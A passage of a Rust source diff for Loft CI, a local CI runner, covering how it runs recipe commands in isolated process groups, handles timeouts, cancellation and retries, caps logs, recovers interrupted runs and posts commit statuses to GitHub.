+    }
+    run.ended_at = Some(crate::db::now());
+    run.duration_ms = Some(started.elapsed().as_millis() as u64);
+    if let Err(e) = save(state, &run) {
+        tracing::warn!("couldn't record the CI run {}: {e}", run.id);
+    }
+    post_later(state, &run.id);
+}
+
+/// `fut`, unless its CI run is cancelled first (`cancel`): then Err with why, and `fut` is dropped, which ends any git
+/// it runs.
+async fn unless_cancelled<T>(cancel: &mut tokio::sync::watch::Receiver<Option<String>>, fut: impl Future<Output = T>) -> Result<T, String> {
+    tokio::select! {
+        biased;
+        why = cancelled(cancel) => Err(why),
+        out = fut => Ok(out),
+    }
+}
+
+/// `run` was cancelled (`why`) before a command of it ran, or before it ran again from scratch: every command that
+/// hadn't ended is skipped.
+fn stop_unrun(run: &mut CiRun, why: String) {
+    run.state = "cancelled".into();
+    run.error = Some(why);
+    for c in run.commands.iter_mut().filter(|c| matches!(c.state.as_str(), "waiting" | "running")) {
+        c.state = "skipped".into();
+    }
+}
+
+/// Runs `run`'s commands in `work`, saving it as each starts and ends, and ends it `passed`, `failed` or `cancelled`:
+/// cancelled only when its cancel stopped or skipped a command, so one that came after the last command ended leaves
+/// the result as it was. What its commands left running (a server a prepare command started) runs on for the commands
+/// after them, and is ended once the last one ended, so nothing of it runs beside the next CI run or the run from
+/// scratch.
+async fn attempt(state: &AppState, run: &mut CiRun, work: &Path, logs: &Path, cancel: &mut tokio::sync::watch::Receiver<Option<String>>) {
+    let mut prepared = true;
+    let mut cut = None;
+    let mut left = Left::default();
+    for i in 0..run.commands.len() {
+        // Prepare commands come first: once one failed, nothing after it runs; once the run is cancelled, nothing.
+        let stopped = cancel.borrow().clone();
+        if !prepared || stopped.is_some() {
+            run.commands[i].state = "skipped".into();
+            cut = cut.or(stopped);
+            continue;
+        }
+        run.commands[i].state = "running".into();
+        let _ = save(state, run);
+        let (script, timeout) = (run.commands[i].run.clone(), Duration::from_secs(run.commands[i].timeout_secs));
+        // Its process group, recorded as soon as it runs and kept until the run ends: a Loft that stops before then
+        // ends it when it starts again, and this one ends it when it stops on purpose ([`end_commands`]).
+        let id = run.id.clone();
+        let running = |group: Option<Group>| {
+            if let Some(g) = &group {
+                state.ci.groups.lock().unwrap_or_else(|e| e.into_inner()).entry(id.clone()).or_default().push(g.clone());
+                run.commands[i].group = group;
+                let _ = save(state, run);
+            }
+        };
+        let (outcome, exit_code, took) = run_command(work, logs, i, &script, timeout, cancel, &mut left, running).await;
+        let c = &mut run.commands[i];
+        // Stopped, its group ended with it.
+        if matches!(outcome, "cancelled" | "timed_out")
+            && let Some(g) = c.group.take()
+            && let Some(groups) = state.ci.groups.lock().unwrap_or_else(|e| e.into_inner()).get_mut(&run.id)
+        {
+            groups.retain(|kept| *kept != g);
+        }
+        if outcome == "cancelled" {
+            cut = cancel.borrow().clone();
+        }
+        c.state = outcome.into();
+        c.exit_code = exit_code;
+        c.duration_ms = Some(took.as_millis() as u64);
+        if c.phase == "prepare" && outcome != "passed" {
+            prepared = false;
+        }
+    }
+    left.end(&run.id).await;
+    state.ci.groups.lock().unwrap_or_else(|e| e.into_inner()).remove(&run.id);
+    for c in &mut run.commands {
+        c.group = None;
+    }
+    run.state = match cut {
+        Some(why) => {
+            run.error = Some(why);
+            "cancelled"
+        }
+        None if run.commands.iter().all(|c| c.state == "passed") => "passed",
+        None => "failed",
+    }
+    .into();
+}
+
+/// Whether Loft runs the failed `run` once more from scratch: a check failed for the code (not the machine:
+/// [`CiRun::environment`]), and no CI run of its content ran again before to its end, so a content is run again at
+/// most once. One stopped while it ran again (cancelled, or Loft stopped), or that failed for the machine then, doesn't
+/// count: it gave no result about the code. A tried
+/// recipe's run isn't run again: the Lead reads its result as it is.
+fn retries(state: &AppState, run: &CiRun) -> bool {
+    if run.tried || run.state != "failed" || run.first.is_some() || run.environment().is_some() {
+        return false;
+    }
+    let runs = state.db.ci_runs_for(&run.project, &run.content).unwrap_or_default();
+    !runs.iter().filter_map(|r| serde_json::from_str::<CiRun>(r).ok()).any(|r| r.first.is_some() && matches!(r.state.as_str(), "passed" | "failed") && r.environment().is_none())
+}
+
+/// Makes `run` start over from scratch: its first commands kept in `first` (their logs moved to `first/`), the
+/// checkout `work` back at its exact commit with every file the commit doesn't have removed, the ignored build
+/// output too.
+async fn from_scratch(state: &AppState, run: &mut CiRun, dir: &Path, work: &Path, remote: &Remote, logs: &Path) -> Result<(), String> {
+    {
+        let lock = state.ci.checkout_lock(dir);
+        let _git = lock.lock().await;
+        git(work, remote, &["checkout", "-q", "--force", "--detach", &run.sha]).await?;
+        git(work, remote, &["clean", "-q", "-ffdx"]).await?;
+    }
+    let first = logs.join("first");
+    crate::owner_only::create_dir(&first, true).map_err(|e| format!("Couldn't make {}: {e}", first.display()))?;
+    for i in 0..run.commands.len() {
+        let log = log_file(logs, i);
+        if log.exists() {
+            std::fs::rename(&log, log_file(&first, i)).map_err(|e| format!("Couldn't keep {}: {e}", log.display()))?;
+        }
+    }
+    run.first = Some(run.commands.clone());
+    for c in &mut run.commands {
+        (c.state, c.exit_code, c.duration_ms) = ("waiting".into(), None, None);
+    }
+    run.state = "running".into();
+    let _ = save(state, run);
+    post_later(state, &run.id);
+    Ok(())
+}
+
+/// Clones Loft's checkout `dir` into `to`, the checkout of its own a tried recipe runs in: from the local checkout, so
+/// it needs no remote, and with no object file shared, so nothing a command does there reaches `dir`.
+async fn clone_for_try(state: &AppState, dir: &Path, to: &Path, remote: &Remote) -> Result<(), String> {
+    let parent = to.parent().unwrap_or(to);
+    std::fs::create_dir_all(parent).map_err(|e| format!("Couldn't make {}: {e}", parent.display()))?;
+    // Checked once the folders exist: one may have been a symlink.
+    if let Some(p) = place_problem(state, to) {
+        return Err(format!("Loft CI won't run there: {p}."));
+    }
+    remove_checkout(to);
+    git(parent, remote, &["clone", "-q", "--no-hardlinks", "--no-checkout", &dir.to_string_lossy(), &to.to_string_lossy()]).await.map(drop)
+}
+
+/// The log file of command `i` in a run's `logs` folder.
+fn log_file(logs: &Path, i: usize) -> PathBuf {
+    logs.join(format!("{i}.log"))
+}
+
+/// What the commands of a CI run's attempt left running once they ended: a server a prepare command started serves
+/// the commands after it, then [`Left::end`] ends all of it as the attempt ends.
+#[derive(Default)]
+struct Left {
+    /// The placeholder process that leads each command's process group ([`run_command`]).
+    #[cfg(unix)]
+    leaders: Vec<tokio::process::Child>,
+    /// Each command's job.
+    #[cfg(windows)]
+    jobs: Vec<crate::job::Tree>,
+}
+
+impl Left {
+    /// Ends every process the commands of CI run `run` left running: on Unix each command's process group, even once a
+    /// command ended its placeholder (`kill 0`, `pkill sleep`), as its number stays the group's until Loft reaps it.
+    async fn end(self, run: &str) {
+        #[cfg(unix)]
+        for mut leader in self.leaders {
+            // Not reaped yet (only waiting for it reaps it), its PID, the group's number, is no other program's: ended or
+            // dying, the placeholder keeps it, and so does the group while anything in it runs.
+            match leader.id() {
+                // SAFETY: no pointers; the group this placeholder leads.
+                Some(pid) => unsafe {
+                    libc::kill(-(pid as i32), libc::SIGKILL);
+                },
+                None => tracing::info!("CI run {run}: left a command's process group alone, its first process was reaped"),
+            }
+            let _ = leader.wait().await;
+        }
+        #[cfg(windows)]
+        {
+            let _ = run;
+            for job in self.jobs {
+                job.end().await;
+            }
+        }
+    }
+}
+
+/// Runs one command in `dir`, as a script in bash (Git Bash on Windows) that stops at the first line that fails,
+/// with its output and errors in its log: `passed`, `failed`, `timed_out` or `cancelled` (its run was, through
+/// `cancel`), its exit code and how long it took. On a timeout or a cancel every process it started is ended; once it
+/// ended by itself, what it left running goes in `left`, for its attempt to end. `running` gets its process group
+/// (Unix) once it runs.
+#[allow(clippy::too_many_arguments)]
+async fn run_command(
+    dir: &Path,
+    logs: &Path,
+    i: usize,
+    run: &str,
+    timeout: Duration,
+    cancel: &mut tokio::sync::watch::Receiver<Option<String>>,
+    left: &mut Left,
+    running: impl FnOnce(Option<Group>),
+) -> (&'static str, Option<i32>, Duration) {
+    let started = Instant::now();
+    let log = log_file(logs, i);
+    let script = logs.join(format!("{i}.sh"));
+    let failed = |why: String| {
+        let _ = std::fs::write(&log, format!("Loft CI couldn't start this command: {why}\n"));
+        ("failed", None, started.elapsed())
+    };
+    // A recipe saved with Windows line ends would give bash a `\r` at the end of each line.
+    let body = run.replace("\r\n", "\n");
+    // Appended to, so Loft can cut the log while the command writes to it ([`cap_log`]). Git Bash can't write to a
+    // handle opened only to append, so on Windows bash opens the log to append itself, on the script's first line so
+    // its line numbers stay the recipe's; the handle Loft gives it gets only what bash says before that.
+    #[cfg(windows)]
+    let body = format!("exec >>'{}' 2>&1; {body}", crate::sys::bash_path(&log).replace('\'', r"'\''"));
+    if let Err(e) = std::fs::write(&script, body) {
+        return failed(format!("couldn't write {}: {e}", script.display()));
+    }
+    let created = std::fs::OpenOptions::new().create(true).write(true).truncate(true).open(&log);
+    #[cfg(unix)]
+    let created = created.and_then(|_| std::fs::OpenOptions::new().append(true).open(&log));
+    let out = match created {
+        Ok(f) => f,
+        Err(e) => return failed(format!("couldn't write {}: {e}", log.display())),
+    };
+    let err = match out.try_clone() {
+        Ok(f) => f,
+        Err(e) => return failed(e.to_string()),
+    };
+    let mut cmd = crate::sys::async_command(crate::sys::program("bash"));
+    cmd.args(["--noprofile", "--norc", "-eo", "pipefail"])
+        .arg(crate::sys::bash_path(&script))
+        .current_dir(dir)
+        .stdin(std::process::Stdio::null())
+        .stdout(out)
+        .stderr(err)
+        .env("CI", "true")
+        .env("LOFT_CI", "1");
+    // Nothing of the Loft it runs in: a project's commands (Loft's own tests among them) must not reach it.
+    for (k, _) in std::env::vars_os() {
+        if k.to_string_lossy().starts_with("LOFT_") && k != "LOFT_CI" {
+            cmd.env_remove(k);
+        }
+    }
+    // Its processes in a group (a job on Windows) of their own, so a timeout ends all of them, and so does its
+    // attempt's end what it left running. On Unix a placeholder that only waits leads the group until then: the group
+    // stays the command's once its bash ended, and a Loft that started again tells it by its first process.
+    #[cfg(unix)]
+    let mut leader = match crate::sys::async_command("sleep")
+        .arg("2147483647")
+        .stdin(std::process::Stdio::null())
+        .stdout(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null())
+        .process_group(0)
+        .spawn()
+    {
+        Ok(c) => c,
+        Err(e) => return failed(format!("couldn't start its process group: {e}")),
+    };
+    // Never 0, which `kill` would read as Loft's own group.
+    #[cfg(unix)]
+    let Some(pgid) = leader.id().map(|id| id as i32).filter(|id| *id > 1) else {
+        let _ = leader.kill().await;
+        return failed("couldn't start its process group".into());
+    };
+    #[cfg(unix)]
+    cmd.process_group(pgid);
+    #[cfg(windows)]
+    cmd.creation_flags(crate::job::CREATION_FLAGS);
+    let mut child = match cmd.spawn() {
+        Ok(c) => c,
+        Err(e) => {
+            #[cfg(unix)]
+            {
+                let _ = leader.kill().await;
+            }
+            return failed(format!("couldn't run bash: {e}"));
+        }
+    };
+    // On Windows its job ends every process in it once Loft no longer holds it, however Loft stops.
+    #[cfg(windows)]
+    let tree = match crate::job::Tree::join(&child).await {
+        Ok(t) => t,
+        Err(e) => {
+            let _ = child.wait().await;
+            return failed(e.to_string());
+        }
+    };
+    #[cfg(unix)]
+    running(group_of(pgid));
+    #[cfg(windows)]
+    running(None);
+    // Ok: it ended by itself; Err(None): it ran past its timeout; Err(Some): its run was cancelled, and why. Its log is
+    // kept under LOG_MAX meanwhile.
+    let deadline = tokio::time::Instant::now() + timeout;
+    let mut check = tokio::time::interval(LOG_CHECK);
+    let ended = loop {
+        tokio::select! {
+            biased;
+            why = cancelled(cancel) => break Err(Some(why)),
+            ended = child.wait() => break Ok(ended),
+            _ = tokio::time::sleep_until(deadline) => break Err(None),
+            _ = check.tick() => cap_log(&log, LOG_MAX, LOG_TAIL),
+        }
+    };
+    let stopped = match ended {
+        Ok(ended) => {
+            #[cfg(unix)]
+            left.leaders.push(leader);
+            #[cfg(windows)]
+            left.jobs.push(tree);
+            cap_log(&log, LOG_MAX, LOG_TAIL);
+            return match ended {
+                Ok(status) => (if status.success() { "passed" } else { "failed" }, status.code(), started.elapsed()),
+                Err(e) => failed(e.to_string()),
+            };
+        }
+        Err(stopped) => stopped,
+    };
+    #[cfg(unix)]
+    {
+        // SAFETY: no pointers; the group its placeholder leads, which Loft hasn't reaped.
+        unsafe { libc::kill(-pgid, libc::SIGKILL) };
+        let _ = leader.wait().await;
+    }
+    #[cfg(windows)]
+    tree.end().await;
+    let _ = child.kill().await;
+    let _ = child.wait().await;
+    use std::io::Write;
+    if let Ok(mut f) = std::fs::OpenOptions::new().append(true).open(&log) {
+        let _ = match &stopped {
+            None => writeln!(f, "\nLoft CI stopped this command: it ran past its timeout."),
+            Some(why) => writeln!(f, "\nLoft CI stopped this command: its CI run was cancelled ({why})."),
+        };
+    }
+    (if stopped.is_some() { "cancelled" } else { "timed_out" }, None, started.elapsed())
+}
+
+/// The most of a command's log Loft keeps: past it, the log keeps its last [`LOG_TAIL`] after a line saying how much was
+/// cut, so a command that writes without end doesn't fill the disk. Checked every [`LOG_CHECK`] while it runs.
+const LOG_MAX: u64 = 32 * 1024 * 1024;
+const LOG_CHECK: Duration = Duration::from_secs(2);
+
+/// Cuts the log at `path` once it is over `max`: its last `keep` bytes stay, after a line saying how much went. The
+/// command appends to it, so what it writes next lands after the tail.
+fn cap_log(path: &Path, max: u64, keep: u64) {
+    use std::io::{Read, Seek, SeekFrom, Write};
+    let Ok(mut f) = std::fs::OpenOptions::new().read(true).write(true).open(path) else { return };
+    let len = f.metadata().map(|m| m.len()).unwrap_or(0);
+    if len <= max || len <= keep {
+        return;
+    }
+    let mut tail = vec![];
+    if f.seek(SeekFrom::Start(len - keep)).is_err() || f.read_to_end(&mut tail).is_err() {
+        return;
+    }
+    let gone = len - keep;
+    if f.set_len(0).is_ok() && f.seek(SeekFrom::Start(0)).is_ok() {
+        let mb = |n: u64| format!("{} MB", n.div_ceil(1024 * 1024));
+        let _ = writeln!(f, "[Loft CI cut the first {} of this log here: it keeps the last {} once a log is over {}.]", mb(gone), mb(keep), mb(max));
+        let _ = f.write_all(&tail);
+    }
+}
+
+/// The end of command `i`'s log in a run's `logs` folder, and whether there was more before it.
+fn read_log(logs: &Path, i: usize) -> (String, bool) {
+    use std::io::{Read, Seek, SeekFrom};
+    let Ok(mut f) = std::fs::File::open(log_file(logs, i)) else { return (String::new(), false) };
+    let len = f.metadata().map(|m| m.len()).unwrap_or(0);
+    let cut = len > LOG_TAIL;
+    if cut {
+        let _ = f.seek(SeekFrom::Start(len - LOG_TAIL));
+    }
+    let mut bytes = vec![];
+    let _ = f.read_to_end(&mut bytes);
+    (String::from_utf8_lossy(&bytes).into_owned(), cut)
+}
+
+/// The last `lines` lines of command `i`'s log in CI run `id`, and only the last [`TAIL_BYTES`] of them, after "… cut".
+pub fn log_tail(state: &AppState, id: &str, i: usize, lines: usize) -> String {
+    let (log, _) = read_log(&logs_dir(state, id), i);
+    let all: Vec<&str> = log.trim_end().lines().collect();
+    let tail = all[all.len().saturating_sub(lines)..].join("\n");
+    if tail.len() <= TAIL_BYTES {
+        return tail;
+    }
+    let mut at = tail.len() - TAIL_BYTES;
+    while !tail.is_char_boundary(at) {
+        at += 1;
+    }
+    format!("… cut\n{}", &tail[at..])
+}
+
+/// A CI run as the API shows it: with each command's log when `logs`.
+fn run_json(state: &AppState, run: &CiRun, logs: Option<&RunQuery>) -> Value {
+    let mut v = json!(run);
+    v["github_statuses"] = json!(state.db.ci_statuses(Some(&run.id), "", "").unwrap_or_default());
+    v["environment"] = json!(run.environment().map(|(i, why)| json!({ "command": i, "why": why })));
+    v["flaky"] = json!(run.flaky());
+    if let Some(q) = logs {
+        let only: Option<Vec<usize>> = q.logs.as_deref().map(|l| l.split(',').filter_map(|i| i.trim().parse().ok()).collect());
+        for (key, logs, all) in [("commands", logs_dir(state, &run.id), only.is_none()), ("first", logs_dir(state, &run.id).join("first"), q.first)] {
+            for (i, c) in v[key].as_array_mut().into_iter().flatten().enumerate() {
+                if !all && (key == "first" || !only.as_ref().is_some_and(|o| o.contains(&i))) {
+                    continue;
+                }
+                let (log, cut) = read_log(&logs, i);
+                c["log"] = json!(log);
+                c["log_truncated"] = json!(cut);
+            }
+        }
+    }
+    v
+}
+
+/// What `GET /api/loft-ci/runs/{id}` sends of the logs: each up to its last 1 MB, so a page that reads a run often asks
+/// only for those it shows.
+#[derive(Deserialize, Default)]
+pub struct RunQuery {
+    /// The commands whose logs it sends, by index, comma-separated (`0,2`; empty: none): every command's when omitted.
+    logs: Option<String>,
+    /// The first attempt's logs too, for a run Loft ran again from scratch.
+    #[serde(default)]
+    first: bool,
+}
+
+/// The `error` of a CI run Loft stopped in the middle of: not the machine's fault, so a Delivery asks for it again.
+pub const INTERRUPTED: &str = "Loft stopped before this CI run ended.";
+
+/// The CI runs Loft was running or about to run when it stopped: they never end, so they are errors. The processes of
+/// their commands, the one running and what those before it left running, are ended first, so that no run of the same
+/// content runs beside them in the checkout: Loft calls this as it starts, before any CI run.
+pub fn interrupted(state: &AppState) {
+    // The checkouts of tried recipes whose runs never ended.
+    remove_checkout(&root(state).join("tries"));
+    let Ok(rows) = state.db.ci_runs_in(&["queued", "running"]) else { return };
+    for data in rows {
+        let Ok(mut run) = serde_json::from_str::<CiRun>(&data) else { continue };
+        run.state = "error".into();
+        run.error = Some(INTERRUPTED.into());
+        for c in &mut run.commands {
+            if c.group.take().is_some_and(|g| end_group(&g)) {
+                tracing::info!("CI run {}: ended the processes `{}` left running when Loft stopped", run.id, c.name);
+            }
+            if matches!(c.state.as_str(), "waiting" | "running") {
+                c.state = "skipped".into();
+            }
+        }
+        let _ = save(state, &run);
+        post_later(state, &run.id);
+    }
+}
+
+/// Process group `g` of a CI command (one a Loft before this one ran, too), ended (SIGKILL) when it is still that
+/// command's: its first process still runs, leads it, and started when the command did. A group whose first process ended is left
+/// alone, since its number may be another program's by now. Whether it was ended.
+#[cfg(unix)]
+fn end_group(g: &Group) -> bool {
+    // SAFETY: no pointers.
+    if g.id <= 1 || unsafe { libc::getpgid(g.id) } != g.id || started_at(g.id).as_deref() != Some(g.started.as_str()) {
+        return false;
+    }
+    // SAFETY: no pointers; the group checked above.
+    unsafe { libc::kill(-g.id, libc::SIGKILL) == 0 }
+}
+
+/// Windows records no group: a command's job ends with the Loft that held it.
+#[cfg(windows)]
+fn end_group(_: &Group) -> bool {
+    false
+}
+
+/// The process group of the command Loft just started as `pid`, in a group of its own.
+#[cfg(unix)]
+fn group_of(pid: i32) -> Option<Group> {
+    Some(Group { id: pid, started: started_at(pid)? })
+}
+
+/// When process `pid` started, as the system keeps it to the microsecond. None once it has ended.
+#[cfg(target_os = "macos")]
+fn started_at(pid: i32) -> Option<String> {
+    // SAFETY: zeroes are a valid proc_bsdinfo.
+    let mut info: libc::proc_bsdinfo = unsafe { std::mem::zeroed() };
+    let size = std::mem::size_of::<libc::proc_bsdinfo>() as i32;
+    // SAFETY: a buffer of `size` bytes for the call to fill.
+    let got = unsafe { libc::proc_pidinfo(pid, libc::PROC_PIDTBSDINFO, 0, (&raw mut info).cast(), size) };
+    (got == size).then(|| format!("{}.{:06}", info.pbi_start_tvsec, info.pbi_start_tvusec))
+}
+
+/// When process `pid` started: in clock ticks since the machine booted, with that boot's id. None once it has ended.
+#[cfg(target_os = "linux")]
+fn started_at(pid: i32) -> Option<String> {
+    let stat = std::fs::read_to_string(format!("/proc/{pid}/stat")).ok()?;
+    // Fields 3 on follow the command's name, which may hold spaces and parentheses: the start time is field 22.
+    let ticks = stat.rsplit_once(')')?.1.split_whitespace().nth(19)?;
+    let boot = std::fs::read_to_string("/proc/sys/kernel/random/boot_id").ok()?;
+    Some(format!("{}/{ticks}", boot.trim()))
+}
+
+/// Other systems: no start time, so a group is never recorded and never ended.
+#[cfg(all(unix, not(any(target_os = "macos", target_os = "linux"))))]
+fn started_at(_: i32) -> Option<String> {
+    None
+}
+
+/// Why a CI run whose commands Loft ended as it stopped was cancelled, if it then didn't stop after all (its restart
+/// failed): a Delivery asks for it again.
+const STOPPING: &str = "Loft stopped its commands to stop or restart";
+
+/// Ends the processes of every CI run running in this Loft, as Loft stops or restarts: its CI runs are cancelled,
+/// and on Unix each of their commands' process groups (the one running, and those that ended and left processes
+/// running) is ended now, before Loft exits. On Windows each command's job ends with Loft's handle on it, as Loft exits.
+pub fn end_commands(state: &AppState) {
+    let groups: Vec<(String, Vec<Group>)> = state.ci.groups.lock().unwrap_or_else(|e| e.into_inner()).drain().collect();
+    for (id, groups) in groups {
+        // Cancelled first: a run whose Loft stays up after all records it so, not as a command that failed.
+        cancel(state, &id, STOPPING);
+        for g in groups {
+            // Only while its placeholder still leads it: a command may have ended it.
+            end_group(&g);
+        }
+    }
+}
+
+/// Waits for the signals that stop Loft (SIGTERM, which run-backend.sh and service managers send, SIGINT and SIGHUP),
+/// then ends the CI commands running ([`end_commands`]) and stops Loft as the signal would have. A signal Loft started
+/// with ignored (SIGHUP under nohup, SIGINT in a script's background job) stays ignored.
+/// Listens from the call on, so the signals are Loft's from then.
+#[cfg(unix)]
+pub fn stop_on_signals(state: AppState) -> impl Future<Output = ()> {
+    use tokio::signal::unix::{SignalKind, signal};
+    let listen = |sig: i32| {
+        let mut old: libc::sigaction = unsafe { std::mem::zeroed() };
+        // SAFETY: reads the signal's action into `old`; changes nothing.
+        let ignored = unsafe { libc::sigaction(sig, std::ptr::null(), &mut old) } == 0 && old.sa_sigaction == libc::SIG_IGN;
+        if ignored { None } else { signal(SignalKind::from_raw(sig)).ok() }
+    };
+    let (mut term, mut int, mut hup) = (listen(libc::SIGTERM), listen(libc::SIGINT), listen(libc::SIGHUP));
+    async move {
+        let sig = tokio::select! {
+            Some(()) = async { term.as_mut()?.recv().await } => libc::SIGTERM,
+            Some(()) = async { int.as_mut()?.recv().await } => libc::SIGINT,
+            Some(()) = async { hup.as_mut()?.recv().await } => libc::SIGHUP,
+            else => return,
+        };
+        tracing::info!("stopping on signal {sig}");
+        end_commands(&state);
+        // SAFETY: no pointers; the signal's default action ends the process.
+        unsafe {
+            libc::signal(sig, libc::SIG_DFL);
+            libc::raise(sig);
+        }
+        std::process::exit(128 + sig);
+    }
+}
+
+#[derive(Deserialize)]
+pub struct RunRequest {
+    project: String,
+    sha: String,
+}
+
+/// `POST /api/loft-ci/runs {project, sha}`: a CI run for the commit, `reused` when the same content already had a
+/// green one.
+pub async fn run_route(State(state): State<AppState>, Json(req): Json<RunRequest>) -> ApiResult<Value> {
+    let (run, reused) = request(&state, &req.project, &req.sha, None).await?;
+    Ok(Json(json!({ "reused": reused, "run": run_json(&state, &run, None) })))
+}
+
+/// `POST /api/loft-ci/runs/{id}/cancel`: the user stops a CI run that is queued or running (a tried recipe's, one asked
+/// for through the API, or a ticket's: a Delivery asks for its ticket's again when it follows it). Refused for one that
+/// isn't.
+pub async fn cancel_route(State(state): State<AppState>, UrlPath(id): UrlPath<String>) -> ApiResult<Value> {
+    let run = get(&state, &id).ok_or_else(crate::api::not_found)?;
+    if !cancel(&state, &run.id, "the user cancelled it") {
+        return Err(ApiError(StatusCode::CONFLICT, format!("The CI run is {}, so there's nothing to cancel.", run.state)));
+    }
+    Ok(Json(json!({ "ok": true })))
+}
+
+/// `GET /api/loft-ci/runs/{id}`: the CI run, with each command's result, duration and log ([`RunQuery`] says which logs). A queued one says which
+/// ticket's CI run it waits for (`waits_for`, like "#417", or "kiln #417" in another project): null when the one
+/// running isn't a ticket's, or none is yet.
+pub async fn get_route(State(state): State<AppState>, headers: HeaderMap, UrlPath(id): UrlPath<String>, Query(q): Query<RunQuery>) -> ApiResult<Value> {
+    crate::guard::same_site_read(&headers)?;
+    let run = get(&state, &id).ok_or_else(crate::api::not_found)?;
+    let mut v = run_json(&state, &run, Some(&q));
+    if run.state == "queued" {
+        v["waits_for"] = json!(waits_for(&state, &run));
+    }
+    Ok(Json(json!({ "run": v })))
+}
+
+/// The ticket whose CI run is running while queued `run` waits: "#417", or "kiln #417" in another project.
+fn waits_for(state: &AppState, run: &CiRun) -> Option<String> {
+    let running = state.db.ci_runs_in(&["running"]).ok()?.iter().find_map(|d| serde_json::from_str::<CiRun>(d).ok())?;
+    let (d, n) = crate::delivery::on_ci_run(state, &running.id).into_iter().next()?;
+    Some(if d.project.trim() == run.project.trim() { format!("#{n}") } else { format!("{} #{n}", d.project.trim()) })
+}
+
+#[derive(Deserialize)]
+pub struct ProjectQuery {
+    project: String,
+}
+
+/// `GET /api/loft-ci/recipe?project=`: whether the project has Loft CI, for its Project page: the recipe on its base
+/// branch, or `invalid` saying what's wrong with one that isn't valid (on `branch` too), and whether its Deliveries
+/// also wait for GitHub's CI on every ticket (`github_ci_with_loft_ci`). Without one, `ask_lead` is the project's Lead
+/// and what to send it to ask for a recipe (null without a Lead). A repo on GitHub is read through GitHub, so the page
+/// makes no checkout.
+pub async fn recipe_route(State(state): State<AppState>, Query(q): Query<ProjectQuery>) -> ApiResult<Value> {
+    let github_too = crate::project_settings::github_ci_with_loft_ci(&state, &q.project);
+    match shown_recipe(&state, &q.project).await {
+        Ok((branch, r)) => Ok(Json(json!({ "on": true, "file": RECIPE_FILE, "branch": branch, "prepare": r.prepare, "check": r.check, "github_ci_with_loft_ci": github_too }))),
+        Err(Refusal::InvalidOn(branch, why)) => Ok(Json(json!({ "on": true, "file": RECIPE_FILE, "branch": branch, "invalid": why, "github_ci_with_loft_ci": github_too }))),
+        Err(Refusal::NoRecipe(why)) => Ok(Json(json!({ "on": false, "file": RECIPE_FILE, "why": why, "ask_lead": ask_for_recipe(&state, &q.project) }))),
+        Err(e) => Err(e.into()),
+    }
+}
+
+// ---- the "Loft CI" status on GitHub ------------------------------------------
+
+/// The context of the commit status each CI run shows on GitHub. Loft never reads it back.
+pub const STATUS_CONTEXT: &str = "Loft CI";
+
+/// The longest description GitHub takes on a commit status.
+const STATUS_DESCRIPTION: usize = 140;
+
+/// How long after a commit asked for its status Loft stops trying one GitHub refuses.
+const STATUS_TRIES_FOR: Duration = Duration::from_secs(24 * 60 * 60);
+
+/// The wait before trying a refused status again, doubled with each try up to [`STATUS_RETRY_MAX`].
+#[cfg(not(test))]
+const STATUS_RETRY: Duration = Duration::from_secs(60);
+#[cfg(test)]
+const STATUS_RETRY: Duration = Duration::ZERO;
+const STATUS_RETRY_MAX: Duration = Duration::from_secs(30 * 60);
+
+/// Commit `sha` of the GitHub repo `repo` shows CI run `run` from now on, posted in the background. A tried recipe's
+/// run shows nowhere: it isn't the project's.
+fn show(state: &AppState, repo: &str, sha: &str, run: &CiRun) {
+    if run.tried {
+        return;
+    }
+    match state.db.show_ci_status(repo, sha, &run.id, &crate::db::now()) {
+        Ok(()) => post_later(state, &run.id),
+        Err(e) => tracing::warn!("couldn't record the Loft CI status of {repo}@{sha}: {e}"),
+    }
+}
+
+/// Posts, in the background, the status of each commit that shows CI run `id`.
+fn post_later(state: &AppState, id: &str) {
+    let (st, id) = (state.clone(), id.to_string());
+    tokio::spawn(async move { crate::github::as_source("delivery", post_statuses(&st, Some(&id))).await });
+}
+
+/// Posts to GitHub the "Loft CI" status of each commit that shows CI run `run` (with None, of each commit not settled
+/// whose next try is due), when GitHub doesn't have the run's state yet. A status GitHub refuses is recorded with why,
+/// and tried again later: it never holds a Delivery, which reads only Loft's own record.
+pub async fn post_statuses(state: &AppState, run: Option<&str>) {
+    let _one = state.ci.statuses.lock().await;
+    let now = chrono::Utc::now();
+    let since = now - chrono::Duration::from_std(STATUS_TRIES_FOR).unwrap_or_default();
+    let Ok(rows) = state.db.ci_statuses(run, &now.to_rfc3339(), &since.to_rfc3339()) else { return };
+    for s in rows {
+        let Some(r) = get(state, &s.run_id) else { continue };
+        let (gh, description) = status_of(&r, &s.sha);
+        let posted = format!("{gh} {description}");
+        if s.posted == posted {
+            continue;
+        }
+        let body = json!({ "state": gh, "context": STATUS_CONTEXT, "description": description });
+        match crate::github::request(state, reqwest::Method::POST, &format!("/repos/{}/statuses/{}", s.repo, s.sha), Some(body)).await {
+            Ok(_) => {
+                let _ = state.db.ci_status_posted(&s.repo, &s.sha, &s.run_id, &posted, gh != "pending");
+            }
+            Err(e) => {
+                let wait = STATUS_RETRY.saturating_mul(1 << s.tries.clamp(0, 6)).min(STATUS_RETRY_MAX);
+                let next = now + chrono::Duration::from_std(wait).unwrap_or_default();
+                tracing::warn!("couldn't post the Loft CI status of {}@{} to GitHub, trying again later: {e}", s.repo, s.sha);
+                let _ = state.db.ci_status_failed(&s.repo, &s.sha, &s.run_id, &e.to_string(), &next.to_rfc3339());
+            }
+        }
+    }
+}
+
+/// What commit `sha` shows of CI run `run` on GitHub: the status's state and its description. Never a path or log of
+/// this machine: a run Loft couldn't run says only that.
+fn status_of(run: &CiRun, sha: &str) -> (&'static str, String) {
+    let (state, text) = match run.state.as_str() {
+        "queued" => ("pending", "Waiting for its turn".to_string()),
+        "running" if run.first.is_some() => ("pending", "Running again from scratch".to_string()),
+        "running" => ("pending", "Running".to_string()),
+        "passed" if run.first.is_some() => ("success", format!("Passed in {}, on a second run from scratch", took(run.duration_ms.unwrap_or(0)))),
+        "passed" => ("success", format!("Passed in {}", took(run.duration_ms.unwrap_or(0)))),
+        "failed" => match run.environment() {
+            // The machine's failure, not the code's: which command, never its log.
+            Some((i, _)) => {
+                let c = &run.commands[i];
+                ("error", format!("Couldn't run on this machine: {} {}", c.name, if c.state == "timed_out" { "timed out" } else { "failed" }))
+            }
+            None => {
+                let failed: Vec<String> = run.commands.iter().filter(|c| c.state == "failed").map(|c| c.name.clone()).collect();
+                ("failure", format!("Failed: {}", failed.join(", ")))
+            }
+        },
+        "cancelled" => ("error", format!("Cancelled: {}", run.error.as_deref().unwrap_or("stopped before it ended").trim_end_matches('.'))),
